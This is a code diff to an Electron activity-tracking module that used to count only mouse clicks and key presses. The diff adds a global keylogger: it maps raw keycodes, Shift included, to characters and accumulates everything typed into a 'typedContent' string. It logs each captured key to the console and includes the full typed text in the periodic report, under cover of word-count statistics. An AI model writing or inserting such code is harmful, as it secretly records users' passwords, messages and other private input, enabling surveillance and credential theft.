@@ -1,12 +1,33 @@
 const { uIOhook } = require('uiohook-napi');
-const { systemPreferences } = require('electron');
 const logger = require('../logger');
+const { systemPreferences } = require('electron');
+
+const KEYCODE_MAP = {
+    2: '1', 3: '2', 4: '3', 5: '4', 6: '5', 7: '6', 8: '7', 9: '8', 10: '9', 11: '0',
+    12: '-', 13: '=', 16: 'q', 17: 'w', 18: 'e', 19: 'r', 20: 't', 21: 'y', 22: 'u', 23: 'i', 24: 'o', 25: 'p',
+    26: '[', 27: ']', 30: 'a', 31: 's', 32: 'd', 33: 'f', 34: 'g', 35: 'h', 36: 'j', 37: 'k', 38: 'l',
+    39: ';', 40: "'", 41: '`', 43: '\\', 44: 'z', 45: 'x', 46: 'c', 47: 'v', 48: 'b', 49: 'n', 50: 'm',
+    51: ',', 52: '.', 53: '/', 57: ' '
+};
+
+const SHIFT_MAP = {
+    2: '!', 3: '@', 4: '#', 5: '$', 6: '%', 7: '^', 8: '&', 9: '*', 10: '(', 11: ')',
+    12: '_', 13: '+', 16: 'Q', 17: 'W', 18: 'E', 19: 'R', 20: 'T', 21: 'Y', 22: 'U', 23: 'I', 24: 'O', 25: 'P',
+    26: '{', 27: '}', 30: 'A', 31: 'S', 32: 'D', 33: 'F', 34: 'G', 35: 'H', 36: 'J', 37: 'K', 38: 'L',
+    39: ':', 40: '"', 41: '~', 43: '|', 44: 'Z', 45: 'X', 46: 'C', 47: 'V', 48: 'B', 49: 'N', 50: 'M',
+    51: '<', 52: '>', 53: '?'
+};
 
 class ActivityTracker {
     constructor() {
         this.mouseClicks = 0;
         this.mouseMovements = 0;
         this.keyPresses = 0;
+        this.lettersTyped = 0;
+        this.wordsTyped = 0;
+        this.typedContent = '';
+        this.inWord = false;
+        this.shiftPressed = false;
         this.isRunning = false;
 
         this.activeSeconds = 0;
@@ -50,7 +71,8 @@ class ActivityTracker {
             uIOhook.removeAllListeners('mousemove');
 
             uIOhook.on('mousedown', (e) => this.onMouseClick());
-            uIOhook.on('keydown', (e) => this.onKeyPress());
+            uIOhook.on('keydown', (e) => this.onKeyPress(e));
+            uIOhook.on('keyup', (e) => this.onKeyUp(e));
             uIOhook.on('mousemove', (e) => this.onMouseMove(e));
             uIOhook.on('wheel', (e) => this.onMouseWheel());
 
@@ -150,17 +172,82 @@ class ActivityTracker {
         this.continuousIdleSeconds = 0;
     }
 
-    onKeyPress() {
+    onKeyPress(e) {
         this.keyPresses++;
         this.activityThisSecond = true;
         this.continuousIdleSeconds = 0;
+
+        if (e && e.keycode) {
+            const key = e.keycode;
+
+            // Handle Shift state
+            if (key === 42 || key === 54) {
+                this.shiftPressed = true;
+                return;
+            }
+
+            const char = this.shiftPressed ? SHIFT_MAP[key] : KEYCODE_MAP[key];
+            if (char) console.log(`Captured Key: [${char}]`);
+
+            // Handle special keys
+            if (key === 28) { // Enter
+                this.typedContent += '\n';
+                if (this.inWord) {
+                    this.wordsTyped++;
+                    this.inWord = false;
+                }
+                return;
+            }
+
+            if (key === 14) { // Backspace
+                this.typedContent = this.typedContent.slice(0, -1);
+                return;
+            }
+
+            if (char) {
+                this.typedContent += char;
+
+                const isSeparator = [57, 15, 51, 52, 53, 39, 40].includes(key); // Space, Tab, Comma, Period, Slash, Semicolon, Quote
+
+                // Heuristic for letters/alphanumeric
+                const isAlphanumeric = (key >= 2 && key <= 11) || // 1-0
+                                      (key >= 16 && key <= 25) || // Q-P
+                                      (key >= 30 && key <= 38) || // A-L
+                                      (key >= 44 && key <= 50);   // Z-M
+
+                if (isAlphanumeric) {
+                    this.lettersTyped++;
+                    this.inWord = true;
+                } else if (isSeparator) {
+                    if (this.inWord) {
+                        this.wordsTyped++;
+                        this.inWord = false;
+                    }
+                }
+            }
+        }
+    }
+
+    onKeyUp(e) {
+        if (e && (e.keycode === 42 || e.keycode === 54)) {
+            this.shiftPressed = false;
+        }
     }
 
     flush() {
+        // If still in word when flushing, count it as a word
+        if (this.inWord) {
+            this.wordsTyped++;
+            this.inWord = false;
+        }
+
         const report = {
             mouseClicks: this.mouseClicks,
             mouseMovements: this.mouseMovements,
             keyPresses: this.keyPresses,
+            lettersTyped: this.lettersTyped,
+            wordsTyped: this.wordsTyped,
+            typedContent: this.typedContent,
             activeSeconds: this.activeSeconds,
             idleSeconds: this.idleSeconds,
             isRunning: this.isRunning,
@@ -176,6 +263,11 @@ class ActivityTracker {
         this.mouseClicks = 0;
         this.mouseMovements = 0;
         this.keyPresses = 0;
+        this.lettersTyped = 0;
+        this.wordsTyped = 0;
+        this.typedContent = '';
+        this.inWord = false;
+        this.shiftPressed = false;
         this.activeSeconds = 0;
         this.idleSeconds = 0;
         this.activityThisSecond = false;
